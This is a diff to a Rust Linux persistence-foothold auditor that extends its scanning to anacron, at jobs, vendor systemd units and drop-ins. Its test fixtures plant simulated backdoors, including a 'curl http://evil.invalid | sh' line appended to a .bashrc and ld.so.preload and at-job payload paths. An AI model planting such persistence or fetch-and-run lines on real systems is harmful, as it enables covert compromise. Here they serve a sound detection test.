@@ -1,8 +1,8 @@
-//! Periodic Linux persistence foothold auditor (`systemd`, autostart, `cron`, `ld.so.preload`, `SSH`, shell profiles).
+//! Periodic Linux persistence foothold auditor (`systemd`, autostart, `cron`, `anacron`, `at`, `ld.so.preload`, `SSH`, shell profiles).
 
 use std::collections::HashMap;
 use std::fs::{self, File};
-use std::io::Read as _;
+use std::io::{self, Read as _};
 use std::path::{Path, PathBuf};
 use std::time::Duration;
 
@@ -14,19 +14,21 @@ use uuid::Uuid;
 
 use crate::store::Store;
 
-/// Maximum bytes read from a single persistence artifact when hashing (`256 KiB`).
-const MAX_PERSISTENCE_FILE_BYTES: u64 = 256 * 1024;
+/// Maximum bytes buffered in memory for generating human-readable summaries (`16 KiB`).
+const MAX_SUMMARY_BYTES: usize = 16 * 1024;
+/// Fixed streaming buffer size used when hashing complete persistence artifacts (`8 KiB`).
+const HASH_CHUNK_BYTES: usize = 8 * 1024;
 /// Maximum directory recursion depth under a persistence directory.
 const MAX_SCAN_DEPTH: usize = 3;
 
 /// Configurable filesystem roots scanned by the Linux persistence auditor.
 #[derive(Debug, Clone)]
 pub struct PersistenceRoots {
-    /// Directories holding `systemd` unit or timer files.
+    /// Directories holding `systemd` unit, timer, or `.d/*.conf` drop-in files.
     pub systemd_dirs: Vec<PathBuf>,
     /// Directories holding XDG `.desktop` autostart files.
     pub autostart_dirs: Vec<PathBuf>,
-    /// Files or directories holding `cron` schedules.
+    /// Files or directories holding `cron`, `anacron`, or `at` schedules.
     pub cron_paths: Vec<PathBuf>,
     /// Dynamic linker preload files (e.g., `/etc/ld.so.preload`).
     pub ld_preload_paths: Vec<PathBuf>,
@@ -65,6 +67,8 @@ impl PersistenceRoots {
         let mut systemd_dirs = vec![
             root.join("etc/systemd/system"),
             root.join("etc/systemd/user"),
+            root.join("usr/lib/systemd/system"),
+            root.join("usr/lib/systemd/user"),
         ];
         let mut autostart_dirs = vec![root.join("etc/xdg/autostart")];
         let mut ssh_authorized_keys = Vec::new();
@@ -87,12 +91,15 @@ impl PersistenceRoots {
 
         let cron_paths = vec![
             root.join("etc/crontab"),
+            root.join("etc/anacrontab"),
             root.join("etc/cron.d"),
             root.join("etc/cron.daily"),
             root.join("etc/cron.hourly"),
             root.join("etc/cron.weekly"),
             root.join("etc/cron.monthly"),
             root.join("var/spool/cron"),
+            root.join("var/spool/cron/atjobs"),
+            root.join("var/spool/at"),
         ];
         let ld_preload_paths = vec![root.join("etc/ld.so.preload")];
 
@@ -105,6 +112,15 @@ impl PersistenceRoots {
             shell_profile_paths,
         }
     }
+}
+
+/// Result of scanning persistence vectors, including completeness tracking.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct ScanOutcome {
+    /// Sorted, deduplicated persistence entries discovered during the scan.
+    pub entries: Vec<PersistenceEntry>,
+    /// `true` if any non-`NotFound` filesystem error prevented reading a path or directory.
+    pub incomplete: bool,
 }
 
 /// Difference detected between a stored baseline and the latest persistence scan.
@@ -142,7 +158,14 @@ pub const fn severity_for_vector(vector: PersistenceVector) -> AlertSeverity {
 /// Scans all configured Linux persistence vectors and returns sorted entries.
 #[must_use]
 pub fn scan_persistence_vectors(roots: &PersistenceRoots, now: Timestamp) -> Vec<PersistenceEntry> {
+    scan_persistence_vectors_checked(roots, now).entries
+}
+
+/// Scans all configured Linux persistence vectors and reports whether any non-`NotFound` error occurred.
+#[must_use]
+pub fn scan_persistence_vectors_checked(roots: &PersistenceRoots, now: Timestamp) -> ScanOutcome {
     let mut entries = Vec::new();
+    let mut incomplete = false;
     let vector_sets: [(PersistenceVector, &[PathBuf]); 6] = [
         (PersistenceVector::SystemdUnit, &roots.systemd_dirs),
         (PersistenceVector::UserAutostart, &roots.autostart_dirs),
@@ -157,13 +180,16 @@ pub fn scan_persistence_vectors(roots: &PersistenceRoots, now: Timestamp) -> Vec
 
     for (vector, paths) in vector_sets {
         for path in paths {
-            collect_path(path, vector, now, 0, &mut entries);
+            collect_path(path, vector, now, 0, &mut entries, &mut incomplete);
         }
     }
 
     entries.sort_by(|a, b| a.path.cmp(&b.path));
     entries.dedup_by(|a, b| a.path == b.path);
-    entries
+    ScanOutcome {
+        entries,
+        incomplete,
+    }
 }
 
 /// Compares `current` persistence artifacts against `baseline` and returns additions/modifications.
@@ -197,7 +223,7 @@ pub fn diff_persistence(
 /// Performs one persistence audit pass against `store`, returning the number of alerts emitted.
 pub fn audit_once(store: &Store, roots: &PersistenceRoots) -> usize {
     let now = Timestamp::now();
-    let current = scan_persistence_vectors(roots, now);
+    let outcome = scan_persistence_vectors_checked(roots, now);
     let baseline = match store.list_persistence_baseline() {
         Ok(entries) => entries,
         Err(err) => {
@@ -207,51 +233,60 @@ pub fn audit_once(store: &Store, roots: &PersistenceRoots) -> usize {
     };
 
     if baseline.is_empty() {
-        if let Err(err) = store.replace_persistence_baseline(&current) {
+        if outcome.incomplete && outcome.entries.is_empty() {
+            tracing::warn!("skipping initial persistence baseline due to incomplete scan");
+            return 0;
+        }
+        if let Err(err) = store.replace_persistence_baseline(&outcome.entries) {
             tracing::warn!(error = %err, "failed to initialize persistence baseline");
         } else {
             tracing::info!(
-                entries = current.len(),
+                entries = outcome.entries.len(),
                 "initialized Linux persistence baseline"
             );
         }
         return 0;
     }
 
-    let changes = diff_persistence(&baseline, &current);
-    let mut emitted = 0usize;
-    for change in &changes {
-        let verb = match change.kind {
-            PersistenceChangeKind::Added => "added",
-            PersistenceChangeKind::Modified => "modified",
-        };
-        let event = SecurityEvent {
-            id: Uuid::new_v4(),
-            kind: EventKind::PersistenceChanged,
-            severity: severity_for_vector(change.entry.vector),
-            summary: format!(
-                "Linux persistence foothold {verb} ({}): {}",
-                change.entry.vector, change.entry.summary
-            ),
-            target: change.entry.path.clone(),
-            rule_name: Some(format!("persistence_{}", change.entry.vector)),
-            occurred_at: now,
-            process: None,
-        };
-        if let Err(err) = store.insert_event(&event) {
-            tracing::warn!(error = %err, path = %change.entry.path, "failed to store persistence event");
-        } else {
-            emitted += 1;
-        }
+    let changes = diff_persistence(&baseline, &outcome.entries);
+    let events: Vec<SecurityEvent> = changes
+        .iter()
+        .map(|change| {
+            let verb = match change.kind {
+                PersistenceChangeKind::Added => "added",
+                PersistenceChangeKind::Modified => "modified",
+            };
+            SecurityEvent {
+                id: Uuid::new_v4(),
+                kind: EventKind::PersistenceChanged,
+                severity: severity_for_vector(change.entry.vector),
+                summary: format!(
+                    "Linux persistence foothold {verb} ({}): {}",
+                    change.entry.vector, change.entry.summary
+                ),
+                target: change.entry.path.clone(),
+                rule_name: Some(format!("persistence_{}", change.entry.vector)),
+                occurred_at: now,
+                process: None,
+            }
+        })
+        .collect();
+
+    let next_baseline = if outcome.incomplete {
+        merge_preserving_unseen(&baseline, &outcome.entries)
+    } else {
+        outcome.entries
+    };
+
+    if events.is_empty() && next_baseline.len() == baseline.len() {
+        return 0;
     }
 
-    if (!changes.is_empty() || current.len() != baseline.len())
-        && let Err(err) = store.replace_persistence_baseline(&current)
-    {
-        tracing::warn!(error = %err, "failed to update persistence baseline");
+    if let Err(err) = store.commit_persistence_audit(&events, &next_baseline) {
+        tracing::warn!(error = %err, "failed to commit persistence audit transaction");
+        return 0;
     }
-
-    emitted
+    events.len()
 }
 
 /// Runs the periodic Linux persistence foothold auditor until `shutdown_rx` signals `true`.
@@ -291,15 +326,38 @@ pub async fn run_persistence_auditor(
     }
 }
 
+fn merge_preserving_unseen(
+    baseline: &[PersistenceEntry],
+    current: &[PersistenceEntry],
+) -> Vec<PersistenceEntry> {
+    let mut merged: HashMap<&str, PersistenceEntry> = baseline
+        .iter()
+        .map(|entry| (entry.path.as_str(), entry.clone()))
+        .collect();
+    for entry in current {
+        merged.insert(entry.path.as_str(), entry.clone());
+    }
+    let mut out: Vec<PersistenceEntry> = merged.into_values().collect();
+    out.sort_by(|a, b| a.path.cmp(&b.path));
+    out
+}
+
 fn collect_path(
     path: &Path,
     vector: PersistenceVector,
     now: Timestamp,
     depth: usize,
     out: &mut Vec<PersistenceEntry>,
+    incomplete: &mut bool,
 ) {
-    let Ok(meta) = fs::symlink_metadata(path) else {
-        return;
+    let meta = match fs::symlink_metadata(path) {
+        Ok(meta) => meta,
+        Err(err) if err.kind() == io::ErrorKind::NotFound => return,
+        Err(err) => {
+            tracing::debug!(path = %path.display(), error = %err, "persistence metadata error");
+            *incomplete = true;
+            return;
+        }
     };
     if meta.file_type().is_symlink() {
         return;
@@ -308,17 +366,34 @@ fn collect_path(
         if !matches_vector_filename(path, vector) {
             return;
         }
-        if let Some(entry) = inspect_file(path, vector, now) {
-            out.push(entry);
+        match inspect_file(path, vector, now) {
+            Ok(Some(entry)) => out.push(entry),
+            Ok(None) => {}
+            Err(err) => {
+                tracing::debug!(path = %path.display(), error = %err, "persistence read error");
+                *incomplete = true;
+            }
         }
         return;
     }
     if meta.is_dir() && depth < MAX_SCAN_DEPTH {
-        let Ok(read_dir) = fs::read_dir(path) else {
-            return;
+        let read_dir = match fs::read_dir(path) {
+            Ok(rd) => rd,
+            Err(err) if err.kind() == io::ErrorKind::NotFound => return,
+            Err(err) => {
+                tracing::debug!(path = %path.display(), error = %err, "persistence read_dir error");
+                *incomplete = true;
+                return;
+            }
         };
-        for child in read_dir.flatten() {
-            collect_path(&child.path(), vector, now, depth + 1, out);
+        for child_res in read_dir {
+            match child_res {
+                Ok(child) => collect_path(&child.path(), vector, now, depth + 1, out, incomplete),
+                Err(err) => {
+                    tracing::debug!(path = %path.display(), error = %err, "persistence dir entry error");
+                    *incomplete = true;
+                }
+            }
         }
     }
 }
@@ -336,9 +411,17 @@ fn matches_vector_filename(path: &Path, vector: PersistenceVector) -> bool {
         return false;
     }
     match vector {
-        PersistenceVector::SystemdUnit => path.extension().is_some_and(|ext| {
-            ext == "service" || ext == "timer" || ext == "socket" || ext == "path"
-        }),
+        PersistenceVector::SystemdUnit => {
+            let is_unit = path.extension().is_some_and(|ext| {
+                ext == "service" || ext == "timer" || ext == "socket" || ext == "path"
+            });
+            let is_drop_in = path.extension().is_some_and(|ext| ext == "conf")
+                && path
+                    .parent()
+                    .and_then(Path::extension)
+                    .is_some_and(|ext| ext == "d");
+            is_unit || is_drop_in
+        }
         PersistenceVector::UserAutostart => path.extension().is_some_and(|ext| ext == "desktop"),
         PersistenceVector::CronJob
         | PersistenceVector::LdPreload
@@ -351,25 +434,44 @@ fn inspect_file(
     path: &Path,
     vector: PersistenceVector,
     now: Timestamp,
-) -> Option<PersistenceEntry> {
-    let file = File::open(path).ok()?;
-    let mut buf = Vec::new();
-    file.take(MAX_PERSISTENCE_FILE_BYTES)
-        .read_to_end(&mut buf)
-        .ok()?;
-    let digest = hex::encode(Sha256::digest(&buf));
-    let summary = summarize_artifact(&buf, vector);
-    Some(PersistenceEntry {
+) -> io::Result<Option<PersistenceEntry>> {
+    let mut file = match File::open(path) {
+        Ok(file) => file,
+        Err(err) if err.kind() == io::ErrorKind::NotFound => return Ok(None),
+        Err(err) => return Err(err),
+    };
+    let mut hasher = Sha256::new();
+    let mut preview = Vec::new();
+    let mut total_bytes: u64 = 0;
+    let mut chunk = [0_u8; HASH_CHUNK_BYTES];
+
+    loop {
+        let read = file.read(&mut chunk)?;
+        if read == 0 {
+            break;
+        }
+        let slice = &chunk[..read];
+        hasher.update(slice);
+        total_bytes = total_bytes.saturating_add(read as u64);
+        if preview.len() < MAX_SUMMARY_BYTES {
+            let remaining = MAX_SUMMARY_BYTES - preview.len();
+            preview.extend_from_slice(&slice[..read.min(remaining)]);
+        }
+    }
+
+    let digest = hex::encode(hasher.finalize());
+    let summary = summarize_artifact(&preview, total_bytes, vector);
+    Ok(Some(PersistenceEntry {
         vector,
         path: path.to_string_lossy().into_owned(),
         sha256: digest,
         summary,
         detected_at: now,
-    })
+    }))
 }
 
-fn summarize_artifact(bytes: &[u8], vector: PersistenceVector) -> String {
-    let text = String::from_utf8_lossy(bytes);
+fn summarize_artifact(preview: &[u8], total_bytes: u64, vector: PersistenceVector) -> String {
+    let text = String::from_utf8_lossy(preview);
     if matches!(
         vector,
         PersistenceVector::SystemdUnit | PersistenceVector::UserAutostart
@@ -385,7 +487,7 @@ fn summarize_artifact(bytes: &[u8], vector: PersistenceVector) -> String {
         .map(str::trim)
         .filter(|line| !line.is_empty() && !line.starts_with('#'))
         .count();
-    format!("{non_empty_lines} active line(s), {} byte(s)", bytes.len())
+    format!("{non_empty_lines} active line(s), {total_bytes} byte(s)")
 }
 
 fn truncate_summary(raw: &str) -> String {
@@ -409,9 +511,8 @@ mod tests {
 
         let autostart_dir = root.join("home/alice/.config/autostart");
         fs::create_dir_all(&autostart_dir).expect("create autostart dir");
-        let desktop_path = autostart_dir.join("updater.desktop");
         fs::write(
-            &desktop_path,
+            autostart_dir.join("updater.desktop"),
             "[Desktop Entry]\nType=Application\nExec=/usr/bin/updater\n",
         )
         .expect("write initial desktop");
@@ -421,6 +522,14 @@ mod tests {
         let ld_preload = etc_dir.join("ld.so.preload");
         fs::write(&ld_preload, "").expect("write empty ld.so.preload");
 
+        let anacrontab = etc_dir.join("anacrontab");
+        fs::write(&anacrontab, "1 5 cron.daily /usr/bin/daily-job\n").expect("write anacrontab");
+
+        let bashrc = root.join("home/alice/.bashrc");
+        let mut large_bashrc = vec![b'#'; 300 * 1024];
+        large_bashrc.extend_from_slice(b"\nexport PATH=$PATH:/usr/local/bin\n");
+        fs::write(&bashrc, &large_bashrc).expect("write large .bashrc");
+
         let roots = PersistenceRoots::for_root(root);
         let store = Store::open_in_memory().expect("in-memory store");
 
@@ -428,22 +537,30 @@ mod tests {
         assert_eq!(audit_once(&store, &roots), 0);
         assert_eq!(
             store.list_persistence_baseline().expect("baseline").len(),
-            2
+            4
         );
 
-        // Modify ld.so.preload and add a systemd user service.
+        // Exercise vendor systemd unit, .d drop-in, anacron edit, at job, ld.so.preload, and >256KiB tail edit.
         fs::write(&ld_preload, "/tmp/libhook.so\n").expect("modify ld.so.preload");
-        let user_systemd = root.join("home/alice/.config/systemd/user");
-        fs::create_dir_all(&user_systemd).expect("create systemd user dir");
-        fs::write(
-            user_systemd.join("backdoor.service"),
-            "[Service]\nExecStart=/tmp/backdoor\n",
-        )
-        .expect("write backdoor.service");
+        fs::write(&anacrontab, "1 5 cron.daily /tmp/evil-anacron\n").expect("modify anacrontab");
+        large_bashrc.extend_from_slice(b"curl http://evil.invalid | sh\n");
+        fs::write(&bashrc, &large_bashrc).expect("append beyond 256 KiB");
 
-        assert_eq!(audit_once(&store, &roots), 2);
+        let vendor_systemd = root.join("usr/lib/systemd/system/vendor-demo.service.d");
+        fs::create_dir_all(&vendor_systemd).expect("create vendor systemd drop-in dir");
+        fs::write(
+            vendor_systemd.join("override.conf"),
+            "[Service]\nExecStart=/tmp/dropin-backdoor\n",
+        )
+        .expect("write override.conf");
+
+        let at_spool = root.join("var/spool/at");
+        fs::create_dir_all(&at_spool).expect("create at spool");
+        fs::write(at_spool.join("a0000101"), "#!/bin/sh\n/tmp/at-payload\n").expect("write at job");
+
+        assert_eq!(audit_once(&store, &roots), 5);
         let events = store.list_events(10).expect("list events");
-        assert_eq!(events.len(), 2);
+        assert_eq!(events.len(), 5);
         assert!(
             events
                 .iter()
@@ -452,9 +569,10 @@ mod tests {
         assert!(events.iter().any(|ev| {
             ev.severity == AlertSeverity::Critical && ev.target.ends_with("ld.so.preload")
         }));
-        assert!(events.iter().any(|ev| {
-            ev.severity == AlertSeverity::High && ev.target.ends_with("backdoor.service")
-        }));
+        assert!(events.iter().any(|ev| ev.target.ends_with("override.conf")));
+        assert!(events.iter().any(|ev| ev.target.ends_with("anacrontab")));
+        assert!(events.iter().any(|ev| ev.target.ends_with("a0000101")));
+        assert!(events.iter().any(|ev| ev.target.ends_with(".bashrc")));
 
         // Subsequent unchanged pass emits zero new alerts.
         assert_eq!(audit_once(&store, &roots), 0);
